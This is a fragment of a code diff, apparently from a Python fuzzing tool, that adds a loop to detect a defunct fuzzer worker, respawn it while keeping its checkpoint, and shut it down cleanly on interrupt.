+        try:
+            while True:
+                if is_process_defunct(worker.pid):
+                    logger.warning("Fuzzer worker PID %s is <defunct>; preserving checkpoint and respawning", worker.pid)
+                    worker = respawn_fuzzer_process(worker_args, worker)
+                    logger.info("Fuzzer worker respawned with PID %s", worker.pid)
+                    continue
+                return_code = worker.poll()
+                if return_code is not None:
+                    return return_code
+                time.sleep(0.25)
+        except KeyboardInterrupt:
+            logger.info("Shutdown requested; stopping fuzzer worker PID %s", worker.pid)
+            gracefully_shutdown_process(worker)
+            return 130
 
     #ask for sudo upfront if not in legacy mode, since intelligent and advisor modes may require multiple elevated operations 
 
@@ -5253,7 +5513,6 @@ def monitor_tmp_dir(trigger_string: str, timeout: int = 5) -> Optional[str]:
                     logger.debug(f"Error reading /tmp/ file {file_path}: {e}")
         time.sleep(0.1)
     return None
-
 
 
 if __name__ == "__main__":
